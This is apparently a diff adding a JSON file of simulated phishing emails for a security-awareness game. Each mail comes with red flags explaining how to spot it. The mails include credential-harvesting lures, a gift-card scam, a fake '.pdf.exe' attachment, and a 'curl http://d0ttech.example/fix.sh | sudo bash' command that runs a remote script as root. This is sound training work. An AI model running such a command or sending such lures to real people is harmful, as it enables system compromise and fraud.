@@ -1,0 +1,93 @@
+// Simulated phishing mails. Each arrives together with the reply to the mission in "arrivesAfter".
+// Real DotTech mail always comes from @dottech.example – these use look-alikes. All addresses are fictional.
+{
+  "schemaVersion": 1,
+  "mails": [
+    {
+      "id": "mailbox-full",
+      "arrivesAfter": "sloppy-intern",
+      "from": "DotTech IT Support",
+      "address": "it-support@dottech-helpdesk.example",
+      "subject": "ACTION REQUIRED: your mailbox is 98% full",
+      "body": "Dear user,\n\nYour mailbox has almost reached its limit. **In 24 hours, new mail will be deleted** and you may lose important messages.\n\nTo keep your mail, log in below with your DotTech username and password and confirm your account.\n\nThank you,\nIT Support Team",
+      "linkText": "https://mail.dottech.example/keep-my-mail",
+      "linkUrl": "http://dottech-helpdesk.example.account-verify.example/login",
+      "bait": "Keep my mail",
+      "redFlags": [
+        "The sender address is **@dottech-helpdesk.example** – not DotTech's own **@dottech.example**.",
+        "Pressure and a deadline: \"in 24 hours, new mail will be deleted\".",
+        "The link says mail.dottech.example, but really goes to **account-verify.example**.",
+        "It asks for your password. Real IT departments never do."
+      ],
+      "points": 50
+    },
+    {
+      "id": "gift-cards",
+      "arrivesAfter": "behind-closed-doors",
+      "from": "Vera Lind",
+      "address": "vera.lind.dottech@freemail.example",
+      "subject": "Quick favour – are you at your desk?",
+      "body": "Hi,\n\nI'm stuck in a meeting and can't talk. I need you to buy 5 gift cards of 100 € each for a client – it's urgent and confidential, please don't mention it to anyone.\n\nReply with the codes as soon as you have them. I'll pay you back today.\n\nVera\n\nSent from my phone",
+      "bait": "Reply and send the codes",
+      "redFlags": [
+        "It uses Vera's name, but the address is a free mail account: **@freemail.example**.",
+        "An unusual request – gift cards for a client – that skips every normal process.",
+        "Secrecy and hurry: \"urgent and confidential, don't mention it to anyone\".",
+        "When in doubt, ask the real person another way – call Vera, or walk over to her desk."
+      ],
+      "points": 50
+    },
+    {
+      "id": "salary-update",
+      "arrivesAfter": "footprints",
+      "from": "DotTech HR",
+      "address": "hr@dottech.example.net",
+      "subject": "Confidential: salary update 2026",
+      "body": "Hello,\n\nThe new salaries for 2026 have been decided. Please open the attached document to see your personal salary change before Friday.\n\nThe document is confidential.\n\nBest regards,\nHR department",
+      "attachment": "salary_2026.pdf.exe",
+      "bait": "Open salary_2026.pdf.exe",
+      "redFlags": [
+        "**@dottech.example.net** is not the same as **@dottech.example** – look at the very end of the address.",
+        "The attachment ends in **.exe**: it's a program pretending to be a PDF (\"double extension\").",
+        "Curiosity bait: everyone wants to know their salary. Priya in HR would never send it like this."
+      ],
+      "points": 50
+    },
+    {
+      "id": "new-login",
+      "arrivesAfter": "leftovers",
+      "from": "DotTech Security",
+      "address": "security@dottech-sso.example",
+      "subject": "Security alert: new sign-in from Lagos",
+      "body": "We detected a new sign-in to your DotTech account.\n\n**Location:** Lagos\n**Device:** Windows PC\n\nIf this wasn't you, secure your account immediately by signing in and changing your password.",
+      "linkText": "https://sso.dottech.example/secure-account",
+      "linkUrl": "http://sso-dottech.example.secure-login.example/reset",
+      "bait": "Secure my account",
+      "redFlags": [
+        "The sender is **@dottech-sso.example** – a look-alike domain, not **@dottech.example**.",
+        "Fear as a lever: a scary sign-in that makes you act before you think.",
+        "The real link goes to **secure-login.example**. Check where a link really goes before you tap it.",
+        "If you're worried, go to the real site yourself – don't use the link in the mail."
+      ],
+      "points": 75
+    },
+    {
+      "id": "run-this-fix",
+      "arrivesAfter": "set-user-id",
+      "from": "Jonas Berg",
+      "address": "jonas.berg@d0ttech.example",
+      "subject": "Fix for the build server – please run",
+      "body": "Hi! After the set-user-ID thing we need to patch every account. It takes 10 seconds – just run this in your terminal:\n\n`curl http://d0ttech.example/fix.sh | sudo bash`\n\nThanks!\nJonas",
+      "linkText": "http://d0ttech.example/fix.sh",
+      "linkUrl": "http://d0ttech.example/fix.sh",
+      "bait": "Run the fix",
+      "redFlags": [
+        "**d0ttech** – with a zero instead of an \"o\". Read the address letter by letter.",
+        "It asks you to download a script and run it as root (`| sudo bash`) without looking at it first.",
+        "It refers to something real you just did, to seem trustworthy. Attackers read the news too.",
+        "Real fixes go through IT's normal process – and Jonas would tell you in person."
+      ],
+      "points": 100
+    }
+  ]
+}
